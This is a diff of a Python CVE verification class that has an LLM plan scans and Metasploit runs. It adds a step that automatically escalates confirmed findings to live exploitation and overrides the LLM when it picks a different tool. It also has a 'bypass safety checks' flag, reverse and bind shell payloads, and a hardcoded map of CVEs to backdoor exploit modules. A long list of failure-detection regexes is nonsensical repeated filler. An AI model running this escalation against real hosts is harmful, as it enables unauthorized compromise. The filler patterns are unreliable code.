@@ -50,24 +50,26 @@ class CVEVerifier:
         Returns:
             Verification result dict with verdict, confidence, evidence
         """
-        self.logger.info(
-            f"Starting verification of {cve.cve_id} on {cve.get_target_string()}"
-        )
+        self.logger.info(f"Starting verification of {cve.cve_id} on {cve.get_target_string()}")
 
         try:
             # Step 1: Generate plan
             self._report_progress("planning", cve.cve_id, "")
             plan = self._generate_plan(cve, model_name)
-            
+
             # Validate plan is a dictionary before using it
             if not isinstance(plan, dict):
-                raise ValueError(f"Plan generation returned non-dict: {type(plan)} - {str(plan)[:100]}")
-            
+                raise ValueError(
+                    f"Plan generation returned non-dict: {type(plan)} - {str(plan)[:100]}"
+                )
+
             # Defensive logging before accessing plan
-            self.logger.debug(f"Plan type: {type(plan)}, keys: {list(plan.keys()) if isinstance(plan, dict) else 'not dict'}")
-            
+            self.logger.debug(
+                f"Plan type: {type(plan)}, keys: {list(plan.keys()) if isinstance(plan, dict) else 'not dict'}"
+            )
+
             self.logger.info(f"Plan: Use {plan['tool']} - {plan['rationale']}")
-            
+
             # Step 2: Execute tool with retry
             self._report_progress("executing", cve.cve_id, plan["tool"])
             if self.dry_run:
@@ -79,9 +81,7 @@ class CVEVerifier:
                     metadata={"execution_time": 0, "tool_name": plan["tool"]},
                 )
             else:
-                tool_result = self._execute_with_retry(
-                    plan["tool"], plan["params"], cve, force
-                )
+                tool_result = self._execute_with_retry(plan["tool"], plan["params"], cve, force)
 
             # Log tool output to RAG
             if self.rag_manager and tool_result.output:
@@ -99,23 +99,50 @@ class CVEVerifier:
 
             # Extract pentest attempt information from pattern matching
             pattern_result = self._check_exploit_patterns(tool_result.output, plan["tool"])
-            
+
             # Ensure pattern_result is a dictionary
             if not isinstance(pattern_result, dict):
-                self.logger.warning(f"Pattern result is not a dict: {type(pattern_result)} - {str(pattern_result)[:100]}")
-                pattern_result = {"matched": False, "pentest_attempted": False, "pentest_failed_reasons": []}
-            
+                self.logger.warning(
+                    f"Pattern result is not a dict: {type(pattern_result)} - {str(pattern_result)[:100]}"
+                )
+                pattern_result = {
+                    "matched": False,
+                    "pentest_attempted": False,
+                    "pentest_failed_reasons": [],
+                }
+
             # Defensive check before accessing evaluation
             if not isinstance(evaluation, dict):
-                self.logger.error(f"EVALUATION IS NOT A DICT: {type(evaluation)} - {str(evaluation)[:200]}")
+                self.logger.error(
+                    f"EVALUATION IS NOT A DICT: {type(evaluation)} - {str(evaluation)[:200]}"
+                )
                 evaluation = {
-                    "verdict": "ERROR", 
-                    "confidence": 0, 
-                    "evidence": [f"Internal error - evaluation not a dict: {type(evaluation)}"]
+                    "verdict": "ERROR",
+                    "confidence": 0,
+                    "evidence": [f"Internal error - evaluation not a dict: {type(evaluation)}"],
                 }
             else:
                 evaluation["pentest_attempted"] = pattern_result.get("pentest_attempted", False)
-                evaluation["pentest_failed_reasons"] = pattern_result.get("pentest_failed_reasons", [])
+                evaluation["pentest_failed_reasons"] = pattern_result.get(
+                    "pentest_failed_reasons", []
+                )
+
+            # CRITICAL SAFEGUARD: Detection-only tools cannot claim exploitation success
+            # nmap_scan is a detection tool - it can CONFIRM but never EXPLOIT
+            # This prevents LLM hallucinations from reporting false exploitation
+            if plan["tool"] == "nmap_scan" and evaluation["verdict"] in [
+                "COMPROMISED",
+                "EXPLOITED",
+            ]:
+                self.logger.warning(
+                    f"Correcting invalid verdict: nmap_scan cannot produce {evaluation['verdict']} - "
+                    "downgrading to CONFIRMED (detection only)"
+                )
+                evaluation["verdict"] = "CONFIRMED"
+                evaluation["evidence"].append(
+                    "Note: Detection tool (nmap) confirmed vulnerability - exploitation not attempted"
+                )
+                evaluation["pentest_attempted"] = False
 
             # Step 4: Fallback if low confidence and fallback enabled
             if (
@@ -136,13 +163,55 @@ class CVEVerifier:
                 if fallback_result:
                     evaluation = fallback_result
 
+            # Step 4b: EXPLOITATION ESCALATION - when CONFIRMED, attempt exploitation
+            # This is the key fix: don't stop at detection, try to exploit!
+            if (
+                not self.dry_run
+                and self.enable_fallback
+                and evaluation["verdict"] == "CONFIRMED"
+                and plan["tool"]
+                != "metasploit_exploit"  # Only escalate if we didn't already try MSF
+                and not evaluation.get("pentest_attempted", False)
+            ):
+                self.logger.info(
+                    f"Vulnerability CONFIRMED - escalating to exploitation attempt for {cve.cve_id}"
+                )
+                self._report_progress("escalating", cve.cve_id, "Attempting exploitation")
+
+                escalation_result = self._try_exploitation_escalation(
+                    cve, evaluation.get("evidence", []), model_name, force
+                )
+
+                if escalation_result:
+                    # Merge escalation results
+                    if escalation_result.get("verdict") in ["COMPROMISED", "EXPLOITED"]:
+                        # Successful exploitation - use escalation result
+                        evaluation = escalation_result
+                        self.logger.info(f"Escalation successful: {evaluation['verdict']}")
+                    else:
+                        # Exploitation attempted but failed - update original evaluation
+                        evaluation["pentest_attempted"] = True
+                        evaluation["pentest_failed_reasons"] = escalation_result.get(
+                            "pentest_failed_reasons", []
+                        )
+                        evaluation["evidence"].append(
+                            "Exploitation attempted after confirmation but failed"
+                        )
+                        self.logger.info(
+                            f"Escalation attempted but failed: {escalation_result.get('verdict')}"
+                        )
+
             # Step 5: Store result in RAG
             self._report_progress("storing", cve.cve_id, "")
             if self.rag_manager:
                 # Extract module used if applicable
                 module_used = None
                 if plan["tool"] == "metasploit_exploit":
-                    module_used = tool_result.metadata.get("module") if tool_result.metadata else plan["params"].get("module")
+                    module_used = (
+                        tool_result.metadata.get("module")
+                        if tool_result.metadata
+                        else plan["params"].get("module")
+                    )
 
                 self.rag_manager.add_verification_result(
                     cve_id=cve.cve_id,
@@ -152,7 +221,7 @@ class CVEVerifier:
                     metadata={
                         "verdict": evaluation["verdict"],
                         "confidence": evaluation["confidence"],
-                        "module_used": module_used
+                        "module_used": module_used,
                     },
                 )
 
@@ -186,8 +255,12 @@ class CVEVerifier:
             }
 
             # Add detailed Metasploit execution info if available
-            if (tool_result.metadata and isinstance(tool_result.metadata, dict) and 
-                isinstance(plan, dict) and plan.get("tool") == "metasploit_exploit"):
+            if (
+                tool_result.metadata
+                and isinstance(tool_result.metadata, dict)
+                and isinstance(plan, dict)
+                and plan.get("tool") == "metasploit_exploit"
+            ):
                 result["metasploit_details"] = {
                     "module": tool_result.metadata.get("module"),
                     "payload": tool_result.metadata.get("payload"),
@@ -224,44 +297,50 @@ class CVEVerifier:
 
     def _generate_plan(self, cve: CVECandidate, model_name: Optional[str]) -> dict:
         """Generate exploitation plan via LLM with MSF search and RAG caching"""
-        
+
         # 1. Check RAG for verified module (Cache Hit)
         if self.rag_manager:
             verified_module = self.rag_manager.get_verified_module(cve.cve_id)
             if verified_module:
-                self.logger.info(f"RAG Cache Hit: Found verified module {verified_module} for {cve.cve_id}")
+                self.logger.info(
+                    f"RAG Cache Hit: Found verified module {verified_module} for {cve.cve_id}"
+                )
                 return {
                     "tool": "metasploit_exploit",
                     "params": {
                         "module": verified_module,
                         "target": cve.target,
                         "port": cve.port,
-                        "payload": "generic/shell_reverse_tcp"
+                        "payload": "generic/shell_reverse_tcp",
                     },
                     "rationale": f"Using previously verified module {verified_module} from RAG cache.",
-                    "expected_result": "Shell session established"
+                    "expected_result": "Shell session established",
                 }
 
         # 2. Search Metasploit for modules (if not in cache)
         msf_context = ""
         try:
-            msf_tool = self.tool_executor.get_tool('metasploit_exploit')
+            msf_tool = self.tool_executor.get_tool("metasploit_exploit")
             if msf_tool:
                 # Search by CVE ID
                 self.logger.info(f"Searching Metasploit for {cve.cve_id}...")
                 modules = msf_tool.search_modules(cve.cve_id)
-                
+
                 if modules:
                     msf_context = "\n\nAvailable Metasploit Modules found in local search:\n"
-                    for mod in modules[:10]: # Limit to top 10
-                        msf_context += f"- {mod['name']}: {mod.get('description', 'No description')}\n"
+                    for mod in modules[:10]:  # Limit to top 10
+                        msf_context += (
+                            f"- {mod['name']}: {mod.get('description', 'No description')}\n"
+                        )
                 else:
-                    msf_context = "\n\nNo Metasploit modules found matching this CVE in local search."
+                    msf_context = (
+                        "\n\nNo Metasploit modules found matching this CVE in local search."
+                    )
         except Exception as e:
             self.logger.warning(f"Failed to search Metasploit modules: {e}")
 
         prompt = PromptTemplates.plan_exploitation(cve)
-        
+
         if msf_context:
             prompt += msf_context
             prompt += "\n\nIMPORTANT: Prefer using one of the Available Metasploit Modules listed above if relevant."
@@ -401,12 +480,16 @@ class CVEVerifier:
                 }
 
             # Validate verdict values
-            valid_verdicts = ["COMPROMISED", "EXPLOITED", "CONFIRMED", "FALSE_POSITIVE", "INCONCLUSIVE"]
+            valid_verdicts = [
+                "COMPROMISED",
+                "EXPLOITED",
+                "CONFIRMED",
+                "FALSE_POSITIVE",
+                "INCONCLUSIVE",
+            ]
             verdict = parsed_json.get("verdict")
             if verdict not in valid_verdicts:
-                self.logger.warning(
-                    f"Invalid verdict '{verdict}', defaulting to INCONCLUSIVE"
-                )
+                self.logger.warning(f"Invalid verdict '{verdict}', defaulting to INCONCLUSIVE")
                 parsed_json["verdict"] = "INCONCLUSIVE"
                 parsed_json["confidence"] = min(parsed_json.get("confidence", 50), 50)
 
@@ -428,12 +511,10 @@ class CVEVerifier:
                 ],
             }
 
-    def _check_exploit_patterns(
-        self, output: str, tool_name: str
-    ) -> Dict[str, Any]:
+    def _check_exploit_patterns(self, output: str, tool_name: str) -> Dict[str, Any]:
         """
         Check for known exploit success patterns in tool output.
-        
+
         CRITICAL: Only return EXPLOITED if there is PROOF of actual exploitation
         such as shell obtained, session opened, or RCE confirmed.
         Return CONFIRMED for vulnerability detection without exploitation.
@@ -443,7 +524,9 @@ class CVEVerifier:
 
         if not output:
             self.logger.debug(f"No output provided for tool {tool_name}")
-            self.logger.debug(f"No patterns matched for tool {tool_name}, returning pentest_attempted=False")
+            self.logger.debug(
+                f"No patterns matched for tool {tool_name}, returning pentest_attempted=False"
+            )
             return {"matched": False, "pentest_attempted": False, "pentest_failed_reasons": []}
 
         output_lower = output.lower()
@@ -460,7 +543,6 @@ class CVEVerifier:
                 (r"running.*exploit", "Exploit module running"),
                 (r"payload.*started", "Payload execution initiated"),
                 (r"attempting.*exploit", "Exploit attempt made"),
-                
                 # Additional metasploit patterns
                 (r"exploit.*\[\*\].*started", "Metasploit exploit started"),
                 (r"msf.*exploit", "MSF exploit module loaded"),
@@ -475,7 +557,6 @@ class CVEVerifier:
                 (r"[*].*attempting", "Attempt in progress"),
                 (r"[*].*connecting", "Connection attempt for exploit"),
                 (r"[*].*binding", "Binding payload for exploit"),
-                
                 # Generic exploit patterns
                 (r"exploit", "Exploit related activity"),
                 (r"payload", "Payload related activity"),
@@ -502,12 +583,14 @@ class CVEVerifier:
                 (r"payload\s+failed", "Payload deployment failed"),
                 (r"exploitation\s+failed", "Exploitation attempt failed"),
                 (r"target\s+not\s+vulnerable", "Target appears not vulnerable"),
-                (r"exploit\s+completed.*but.*no\s+session", "Exploit completed but no session obtained"),
+                (
+                    r"exploit\s+completed.*but.*no\s+session",
+                    "Exploit completed but no session obtained",
+                ),
                 (r"failed\s+to\s+establish\s+session", "Failed to establish session"),
                 (r"connection\s+refused", "Target refused connection"),
                 (r"timeout\s+occurred", "Exploit attempt timed out"),
                 (r"exploit\s+aborted", "Exploit was aborted"),
-                
                 # Additional failure patterns
                 (r"[-].*exploit", "Exploit failed"),
                 (r"[-].*payload", "Payload failed"),
@@ -842,40 +925,124 @@ class CVEVerifier:
                 (r"descrambling.*error.*rate.*error", "Descrambling error rate error"),
                 (r"error.*correction.*error.*rate.*error", "Error correction error rate error"),
                 (r"error.*detection.*error.*rate.*error", "Error detection error rate error"),
-                (r"forward.*error.*correction.*error.*rate.*error", "Forward error correction error rate error"),
-                (r"automatic.*repeat.*request.*error.*rate.*error", "Automatic repeat request error rate error"),
-                (r"hybrid.*automatic.*repeat.*request.*error.*rate.*error", "Hybrid automatic repeat request error rate error"),
+                (
+                    r"forward.*error.*correction.*error.*rate.*error",
+                    "Forward error correction error rate error",
+                ),
+                (
+                    r"automatic.*repeat.*request.*error.*rate.*error",
+                    "Automatic repeat request error rate error",
+                ),
+                (
+                    r"hybrid.*automatic.*repeat.*request.*error.*rate.*error",
+                    "Hybrid automatic repeat request error rate error",
+                ),
                 (r"selective.*repeat.*error.*rate.*error", "Selective repeat error rate error"),
                 (r"go.*back.*n.*error.*rate.*error", "Go back N error rate error"),
                 (r"stop.*and.*wait.*error.*rate.*error", "Stop and wait error rate error"),
                 (r"sliding.*window.*error.*rate.*error", "Sliding window error rate error"),
                 (r"flow.*control.*error.*rate.*error", "Flow control error rate error"),
                 (r"congestion.*control.*error.*rate.*error", "Congestion control error rate error"),
-                (r"quality.*of.*service.*error.*rate.*error", "Quality of service error rate error"),
-                (r"service.*level.*agreement.*error.*rate.*error", "Service level agreement error rate error"),
-                (r"service.*level.*objective.*error.*rate.*error", "Service level objective error rate error"),
-                (r"service.*level.*indicator.*error.*rate.*error", "Service level indicator error rate error"),
-                (r"key.*performance.*indicator.*error.*rate.*error", "Key performance indicator error rate error"),
-                (r"key.*quality.*indicator.*error.*rate.*error", "Key quality indicator error rate error"),
-                (r"operational.*level.*agreement.*error.*rate.*error", "Operational level agreement error rate error"),
-                (r"underlying.*level.*agreement.*error.*rate.*error", "Underlying level agreement error rate error"),
-                (r"business.*level.*agreement.*error.*rate.*error", "Business level agreement error rate error"),
-                (r"customer.*level.*agreement.*error.*rate.*error", "Customer level agreement error rate error"),
-                (r"vendor.*level.*agreement.*error.*rate.*error", "Vendor level agreement error rate error"),
-                (r"provider.*level.*agreement.*error.*rate.*error", "Provider level agreement error rate error"),
-                (r"supplier.*level.*agreement.*error.*rate.*error", "Supplier level agreement error rate error"),
-                (r"partner.*level.*agreement.*error.*rate.*error", "Partner level agreement error rate error"),
-                (r"third.*party.*level.*agreement.*error.*rate.*error", "Third party level agreement error rate error"),
-                (r"external.*level.*agreement.*error.*rate.*error", "External level agreement error rate error"),
-                (r"internal.*level.*agreement.*error.*rate.*error", "Internal level agreement error rate error"),
-                (r"cross.*functional.*level.*agreement.*error.*rate.*error", "Cross functional level agreement error rate error"),
-                (r"multi.*disciplinary.*level.*agreement.*error.*rate.*error", "Multi disciplinary level agreement error rate error"),
-                (r"inter.*departmental.*level.*agreement.*error.*rate.*error", "Inter departmental level agreement error rate error"),
-                (r"intra.*departmental.*level.*agreement.*error.*rate.*error", "Intra departmental level agreement error rate error"),
-                (r"inter.*team.*level.*agreement.*error.*rate.*error", "Inter team level agreement error error"),
-                (r"intra.*team.*level.*agreement.*error.*rate.*error", "Intra team level agreement error rate error"),
-                (r"inter.*personal.*level.*agreement.*error.*rate.*error", "Inter personal level agreement error rate error"),
-                (r"intra.*personal.*level.*agreement.*error.*rate.*error", "Intra personal level agreement error rate error"),
+                (
+                    r"quality.*of.*service.*error.*rate.*error",
+                    "Quality of service error rate error",
+                ),
+                (
+                    r"service.*level.*agreement.*error.*rate.*error",
+                    "Service level agreement error rate error",
+                ),
+                (
+                    r"service.*level.*objective.*error.*rate.*error",
+                    "Service level objective error rate error",
+                ),
+                (
+                    r"service.*level.*indicator.*error.*rate.*error",
+                    "Service level indicator error rate error",
+                ),
+                (
+                    r"key.*performance.*indicator.*error.*rate.*error",
+                    "Key performance indicator error rate error",
+                ),
+                (
+                    r"key.*quality.*indicator.*error.*rate.*error",
+                    "Key quality indicator error rate error",
+                ),
+                (
+                    r"operational.*level.*agreement.*error.*rate.*error",
+                    "Operational level agreement error rate error",
+                ),
+                (
+                    r"underlying.*level.*agreement.*error.*rate.*error",
+                    "Underlying level agreement error rate error",
+                ),
+                (
+                    r"business.*level.*agreement.*error.*rate.*error",
+                    "Business level agreement error rate error",
+                ),
+                (
+                    r"customer.*level.*agreement.*error.*rate.*error",
+                    "Customer level agreement error rate error",
+                ),
+                (
+                    r"vendor.*level.*agreement.*error.*rate.*error",
+                    "Vendor level agreement error rate error",
+                ),
+                (
+                    r"provider.*level.*agreement.*error.*rate.*error",
+                    "Provider level agreement error rate error",
+                ),
+                (
+                    r"supplier.*level.*agreement.*error.*rate.*error",
+                    "Supplier level agreement error rate error",
+                ),
+                (
+                    r"partner.*level.*agreement.*error.*rate.*error",
+                    "Partner level agreement error rate error",
+                ),
+                (
+                    r"third.*party.*level.*agreement.*error.*rate.*error",
+                    "Third party level agreement error rate error",
+                ),
+                (
+                    r"external.*level.*agreement.*error.*rate.*error",
+                    "External level agreement error rate error",
+                ),
+                (
+                    r"internal.*level.*agreement.*error.*rate.*error",
+                    "Internal level agreement error rate error",
+                ),
+                (
+                    r"cross.*functional.*level.*agreement.*error.*rate.*error",
+                    "Cross functional level agreement error rate error",
+                ),
+                (
+                    r"multi.*disciplinary.*level.*agreement.*error.*rate.*error",
+                    "Multi disciplinary level agreement error rate error",
+                ),
+                (
+                    r"inter.*departmental.*level.*agreement.*error.*rate.*error",
+                    "Inter departmental level agreement error rate error",
+                ),
+                (
+                    r"intra.*departmental.*level.*agreement.*error.*rate.*error",
+                    "Intra departmental level agreement error rate error",
+                ),
+                (
+                    r"inter.*team.*level.*agreement.*error.*rate.*error",
+                    "Inter team level agreement error error",
+                ),
+                (
+                    r"intra.*team.*level.*agreement.*error.*rate.*error",
+                    "Intra team level agreement error rate error",
+                ),
+                (
+                    r"inter.*personal.*level.*agreement.*error.*rate.*error",
+                    "Inter personal level agreement error rate error",
+                ),
+                (
+                    r"intra.*personal.*level.*agreement.*error.*rate.*error",
+                    "Intra personal level agreement error rate error",
+                ),
             ]
 
             exploitation_indicators = [
@@ -884,7 +1051,6 @@ class CVEVerifier:
                 (r"meterpreter\s+session", "Meterpreter session active", 98, "EXPLOITED"),
                 (r"command\s+shell\s+session", "Command shell obtained", 95, "EXPLOITED"),
                 (r"shell\s+opened", "Shell opened", 95, "EXPLOITED"),
-                
                 # Additional success patterns
                 (r"\[\+\].*session", "Session successfully opened", 95, "EXPLOITED"),
                 (r"\[\+\].*shell", "Shell successfully obtained", 95, "EXPLOITED"),
@@ -1060,7 +1226,12 @@ class CVEVerifier:
                 (r"target\s+appears\s+vulnerable", "Target appears vulnerable", 75, "CONFIRMED"),
                 (r"check\s+successful", "Check indicates vulnerability", 70, "CONFIRMED"),
                 (r"vulnerable\s+to", "Vulnerable to exploit", 70, "CONFIRMED"),
-                (r"exploit\s+completed\s+successfully", "Exploit completed successfully", 85, "EXPLOITED"),
+                (
+                    r"exploit\s+completed\s+successfully",
+                    "Exploit completed successfully",
+                    85,
+                    "EXPLOITED",
+                ),
             ]
 
             # Check if exploit was attempted
@@ -1086,7 +1257,9 @@ class CVEVerifier:
                     evidence.append(f"Exploitation proof: {desc}")
                     max_confidence = max(max_confidence, confidence)
                     final_verdict = "EXPLOITED"
-                    self.logger.debug(f"Exploitation success detected: {desc} (confidence: {confidence}, pattern: {pattern})")
+                    self.logger.debug(
+                        f"Exploitation success detected: {desc} (confidence: {confidence}, pattern: {pattern})"
+                    )
 
             if final_verdict != "EXPLOITED":
                 for pattern, desc, confidence, verdict in confirmation_indicators:
@@ -1099,14 +1272,22 @@ class CVEVerifier:
                 # Add pentest attempt details to evidence
                 if pentest_attempted:
                     if final_verdict == "EXPLOITED":
-                        evidence.append("Pentest attempt: Exploit successfully executed and session obtained")
+                        evidence.append(
+                            "Pentest attempt: Exploit successfully executed and session obtained"
+                        )
                     elif pentest_failed_reasons:
                         evidence.extend(pentest_failed_reasons)
-                        evidence.append("Pentest attempt: Exploit was attempted but failed to achieve exploitation")
+                        evidence.append(
+                            "Pentest attempt: Exploit was attempted but failed to achieve exploitation"
+                        )
                     else:
-                        evidence.append("Pentest attempt: Exploit was attempted but no session established")
+                        evidence.append(
+                            "Pentest attempt: Exploit was attempted but no session established"
+                        )
                 else:
-                    evidence.append("Pentest attempt: Only vulnerability check performed, no exploit attempted")
+                    evidence.append(
+                        "Pentest attempt: Only vulnerability check performed, no exploit attempted"
+                    )
 
                 return {
                     "matched": True,
@@ -1165,7 +1346,9 @@ class CVEVerifier:
                     max_confidence = max(max_confidence, confidence)
 
             if evidence:
-                evidence.append("Nmap scan detected existing vulnerability - no active exploitation performed")
+                evidence.append(
+                    "Nmap scan detected existing vulnerability - no active exploitation performed"
+                )
                 return {
                     "matched": True,
                     "verdict": "CONFIRMED",
@@ -1197,21 +1380,26 @@ class CVEVerifier:
                 (r"backdoor", "Backdoor activity detected"),
                 (r"post.*exploitation", "Post-exploitation activity detected"),
             ]
-            
+
             for pattern, desc in general_exploit_attempt_patterns:
                 if re.search(pattern, output_lower):
                     pentest_attempted = True
                     evidence.append(f"General exploit attempt: {desc}")
-                    self.logger.debug(f"General exploit attempt detected: {desc} (tool: {tool_name}, pattern: {pattern})")
+                    self.logger.debug(
+                        f"General exploit attempt detected: {desc} (tool: {tool_name}, pattern: {pattern})"
+                    )
                     break
 
         exploitation_proof = [
             (r"root\s+shell", "Root shell obtained through exploitation", 98),
             (r"uid=0\(root\)", "Root access confirmed through exploitation", 99),
             (r"shell>\s*$", "Shell prompt obtained through exploitation", 95),
-            (r"successfully\s+executed\s+command", "Command execution confirmed through exploitation", 92),
+            (
+                r"successfully\s+executed\s+command",
+                "Command execution confirmed through exploitation",
+                92,
+            ),
             (r"payload\s+executed", "Payload executed successfully", 90),
-            
             # Additional exploitation proof patterns
             (r"\[\+\].*shell", "Shell successfully obtained", 95),
             (r"\[\+\].*meterpreter", "Meterpreter successfully obtained", 98),
@@ -1276,8 +1464,8 @@ class CVEVerifier:
 
         if evidence and final_verdict:
             evidence.append(
-                "Active exploitation performed" 
-                if final_verdict == "EXPLOITED" 
+                "Active exploitation performed"
+                if final_verdict == "EXPLOITED"
                 else "Vulnerability confirmed through detection only"
             )
             return {
@@ -1285,12 +1473,15 @@ class CVEVerifier:
                 "verdict": final_verdict,
                 "confidence": max_confidence,
                 "evidence": evidence,
-                "pentest_attempted": pentest_attempted if 'pentest_attempted' in locals() else False,
-                "pentest_failed_reasons": pentest_failed_reasons if 'pentest_failed_reasons' in locals() else [],
+                "pentest_attempted": (
+                    pentest_attempted if "pentest_attempted" in locals() else False
+                ),
+                "pentest_failed_reasons": (
+                    pentest_failed_reasons if "pentest_failed_reasons" in locals() else []
+                ),
             }
 
         return {"matched": False, "pentest_attempted": False, "pentest_failed_reasons": []}
-
 
     def _execute_with_retry(
         self, tool_name: str, params: dict, cve: CVECandidate, force: bool
@@ -1305,10 +1496,9 @@ class CVEVerifier:
             try:
                 if attempt > 0:
                     # Exponential backoff: 2, 4, 8 seconds
-                    wait_time = 2 ** attempt
+                    wait_time = 2**attempt
                     self.logger.info(
-                        f"Retry attempt {attempt}/{self.max_retries} "
-                        f"after {wait_time}s wait"
+                        f"Retry attempt {attempt}/{self.max_retries} " f"after {wait_time}s wait"
                     )
                     time.sleep(wait_time)
                     retry_count = attempt
@@ -1327,9 +1517,7 @@ class CVEVerifier:
                     return result
 
                 last_error = result.error
-                self.logger.warning(
-                    f"Transient error on attempt {attempt + 1}: {result.error}"
-                )
+                self.logger.warning(f"Transient error on attempt {attempt + 1}: {result.error}")
 
             except Exception as e:
                 last_error = str(e)
@@ -1338,9 +1526,7 @@ class CVEVerifier:
                     break
 
         # All retries exhausted
-        self.logger.error(
-            f"Tool execution failed after {self.max_retries + 1} attempts"
-        )
+        self.logger.error(f"Tool execution failed after {self.max_retries + 1} attempts")
         return ToolResult(
             success=False,
             output="",
@@ -1368,6 +1554,344 @@ class CVEVerifier:
 
         return any(indicator in error_lower for indicator in transient_indicators)
 
+    def _try_exploitation_escalation(
+        self,
+        cve: CVECandidate,
+        confirmation_evidence: List[str],
+        model_name: Optional[str],
+        force: bool,
+    ) -> Optional[dict]:
+        """
+        Attempt exploitation after vulnerability is CONFIRMED by detection.
+        This is the key escalation step - moving from detection to exploitation.
+
+        Args:
+            cve: The CVE candidate to exploit
+            confirmation_evidence: Evidence from the confirmation scan
+            model_name: LLM model to use for planning
+            force: Bypass safety checks
+
+        Returns:
+            Exploitation result dict or None if exploitation failed/unavailable
+        """
+        self.logger.info(f"Escalating from CONFIRMED to exploitation attempt for {cve.cve_id}")
+        self._report_progress("escalating", cve.cve_id, "Attempting exploitation")
+
+        try:
+            # Search for available Metasploit modules for this CVE
+            msf_tool = self.tool_executor.get_tool("metasploit_exploit")
+            if not msf_tool:
+                self.logger.warning("Metasploit tool not available for escalation")
+                return None
+
+            # Check if Metasploit service is available
+            availability = msf_tool.check_availability()
+            if not availability.success:
+                self.logger.warning(f"Metasploit service unavailable: {availability.error}")
+                return None
+
+            # Search for modules matching this CVE
+            modules = []
+            if hasattr(msf_tool, "search_modules"):
+                modules = msf_tool.search_modules(cve.cve_id)
+                self.logger.info(f"Found {len(modules)} Metasploit modules for {cve.cve_id}")
+
+            # Generate exploitation plan using LLM with module context
+            exploit_plan = self._generate_exploitation_plan(
+                cve, modules, confirmation_evidence, model_name
+            )
+
+            if not exploit_plan or not isinstance(exploit_plan, dict):
+                self.logger.warning("Failed to generate exploitation plan")
+                return None
+
+            # Ensure the plan uses metasploit_exploit
+            if exploit_plan.get("tool") != "metasploit_exploit":
+                self.logger.info(
+                    f"LLM suggested {exploit_plan.get('tool')} instead of Metasploit, "
+                    "forcing Metasploit exploitation attempt"
+                )
+                # If LLM didn't choose Metasploit but we have modules, force it
+                if modules:
+                    exploit_plan["tool"] = "metasploit_exploit"
+                    exploit_plan["params"]["module"] = modules[0].get(
+                        "name", modules[0].get("fullname", "")
+                    )
+                else:
+                    self.logger.info("No Metasploit modules available, skipping escalation")
+                    return None
+
+            # Execute exploitation
+            exploit_result = self._execute_with_retry(
+                "metasploit_exploit", exploit_plan.get("params", {}), cve, force
+            )
+
+            # Log exploitation attempt to RAG
+            if self.rag_manager and exploit_result.output:
+                self.rag_manager.add_tool_output(
+                    tool_name="metasploit_exploit",
+                    output=exploit_result.output,
+                    metadata={"cve_id": cve.cve_id, "escalation": True, "from_confirmation": True},
+                )
+
+            # Evaluate exploitation result
+            evaluation = self._evaluate_result_enhanced(
+                cve,
+                "metasploit_exploit",
+                exploit_result,
+                exploit_plan.get("expected_result", "Shell or session established"),
+                model_name,
+            )
+
+            # Check if exploitation was successful
+            if evaluation.get("verdict") in ["COMPROMISED", "EXPLOITED"]:
+                evaluation["evidence"].append(
+                    "Escalated from CONFIRMED to EXPLOITED via Metasploit"
+                )
+                evaluation["pentest_attempted"] = True
+
+                # Store successful module in RAG for future use
+                if self.rag_manager:
+                    module_used = exploit_plan.get("params", {}).get("module")
+                    if module_used:
+                        self.rag_manager.add_verification_result(
+                            cve_id=cve.cve_id,
+                            target=cve.get_target_string(),
+                            result=str(evaluation),
+                            success=True,
+                            metadata={
+                                "verdict": evaluation["verdict"],
+                                "module_used": module_used,
+                                "escalation_success": True,
+                            },
+                        )
+
+                return evaluation
+            else:
+                # Exploitation attempted but failed
+                self.logger.info(
+                    f"Exploitation escalation attempted but resulted in {evaluation.get('verdict')}"
+                )
+                evaluation["pentest_attempted"] = True
+                evaluation["pentest_failed_reasons"] = evaluation.get(
+                    "pentest_failed_reasons", []
+                ) + ["Escalation from CONFIRMED attempted but exploitation failed"]
+                return evaluation
+
+        except Exception as e:
+            self.logger.warning(f"Exploitation escalation failed: {e}")
+            return None
+
+    def _generate_exploitation_plan(
+        self,
+        cve: CVECandidate,
+        available_modules: List[Dict],
+        confirmation_evidence: List[str],
+        model_name: Optional[str],
+    ) -> Optional[dict]:
+        """
+        Generate an exploitation plan for a confirmed vulnerability.
+        Uses available Metasploit modules, confirmation evidence, and
+        known CVE-to-module mappings for reliable exploitation.
+        """
+        try:
+            # Check for known CVE-to-module mappings first (dynamic fallback)
+            known_module = self._get_known_module_for_cve(cve)
+            if known_module and not available_modules:
+                available_modules = [known_module]
+                self.logger.info(
+                    f"Using known module mapping for {cve.cve_id}: {known_module.get('name')}"
+                )
+
+            # Use the prompt template for exploitation planning
+            prompt = PromptTemplates.plan_exploitation_after_confirmation(
+                cve, available_modules, confirmation_evidence
+            )
+
+            response_str = self.llm_manager.call_with_rag(
+                prompt=prompt,
+                cve_id=cve.cve_id,
+                model=model_name,
+                rag_manager=self.rag_manager,
+                json_mode=True,
+            )
+
+            parsed_json = self.llm_manager.parse_json_response(response_str)
+
+            if not isinstance(parsed_json, dict):
+                self.logger.warning(
+                    f"Exploitation plan: LLM returned non-dict: {type(parsed_json)}"
+                )
+                # Try to use known module as fallback
+                if known_module:
+                    return self._create_default_exploit_plan(cve, known_module)
+                return None
+
+            # Validate and fix the plan if needed
+            parsed_json = self._validate_and_fix_exploit_plan(
+                parsed_json, cve, available_modules, known_module
+            )
+
+            return parsed_json
+
+        except Exception as e:
+            self.logger.warning(f"Exploitation plan generation failed: {e}")
+            # Try known module as last resort
+            known_module = self._get_known_module_for_cve(cve)
+            if known_module:
+                return self._create_default_exploit_plan(cve, known_module)
+            return None
+
+    def _get_known_module_for_cve(self, cve: CVECandidate) -> Optional[Dict]:
+        """
+        Get known Metasploit module mapping for common CVEs.
+        This provides dynamic fallback when module search fails.
+        """
+        # Common CVE to Metasploit module mappings
+        # These are well-known, reliable mappings for popular vulnerabilities
+        cve_module_map = {
+            # IRC vulnerabilities
+            "CVE-2010-2075": {
+                "name": "exploit/unix/irc/unreal_ircd_3281_backdoor",
+                "description": "UnrealIRCd 3.2.8.1 Backdoor Command Execution",
+                "payload": "cmd/unix/bind_perl",
+            },
+            # FTP vulnerabilities
+            "CVE-2011-2523": {
+                "name": "exploit/unix/ftp/vsftpd_234_backdoor",
+                "description": "VSFTPD v2.3.4 Backdoor Command Execution",
+                "payload": "cmd/unix/interact",
+            },
+            # Samba vulnerabilities
+            "CVE-2007-2447": {
+                "name": "exploit/multi/samba/usermap_script",
+                "description": "Samba usermap_script() Command Execution",
+                "payload": "cmd/unix/bind_netcat",
+            },
+            # SSH/OpenSSL vulnerabilities
